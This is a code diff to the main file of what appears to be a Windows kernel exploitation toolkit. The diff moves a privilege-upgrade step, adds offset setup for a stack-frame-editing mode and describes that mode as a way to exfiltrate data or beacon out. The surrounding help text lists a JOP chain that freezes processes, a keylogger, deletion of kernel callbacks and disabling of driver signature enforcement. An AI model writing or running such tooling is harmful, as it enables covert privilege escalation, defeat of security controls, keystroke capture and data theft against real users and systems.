@@ -29,6 +29,13 @@ int main(int argc, char** argv) {
     string s1, s2, s3;
     char* fake_argv[4];
 
+    UINT64 eprocesslocation = driver.GetEPROCESS();
+    if (eprocesslocation == 0)
+    {
+        printf("Need to run as admin, you do not provide an EPROCESS struct. Finding struct now with seDebug\n");
+        eprocesslocation = ExploitKit->admineprocess(); // i dont need the return here  but I need the upgrade
+    }
+
     displayhelp();
 
 
@@ -53,12 +60,7 @@ int main(int argc, char** argv) {
             fake_argv[3] = (char*)s3.c_str();
             argv = fake_argv;
         }
-        UINT64 eprocesslocation = driver.GetEPROCESS();
-        if (eprocesslocation == 0)
-        {
-            printf("Need to run as admin, you do not provide an EPROCESS struct. Finding struct now.\n");
-            eprocesslocation = ExploitKit->admineprocess(); // i dont need the return here  but I need the upgrade
-        }
+
 
         string mode = argv[1];
         if (mode == "dummy") {
@@ -155,7 +157,8 @@ int main(int argc, char** argv) {
             ExploitKit->TestPatternScanning('b'); // b for base
         }
         else if (mode == "frame") {
-            ExploitKit->FrameEdit();
+            ExploitKit->initoffset('f'); //for frame mode
+            ExploitKit->FrameEdit(); //now offset is good to go
         }
     } while (interactive);
 
@@ -177,6 +180,7 @@ void displayhelp() {
     printf(" jop pid. Executes a jop chain to freeze a pid. Can be edited in jop.cpp. This will crash this process.  \n");
     printf(" zjop pid. since jop freezes, this opens a new zombie process to call jop. Does not function without online resolving. \n");
     printf(" key. Starts keylogg monitoring. Works on proxmox keyboard, not sure about usb?  \n");
+    printf(" frame. Creates a new dummy thread and edits the stack frame to call ZwOpenFile to exfil data / beacon out.\n");
     printf(" callback. Deletes kernel callbacks.   \n");
     printf(" dse. Disabled driver signing enforecement. \n");
     printf(" read address. reads an address. \n");
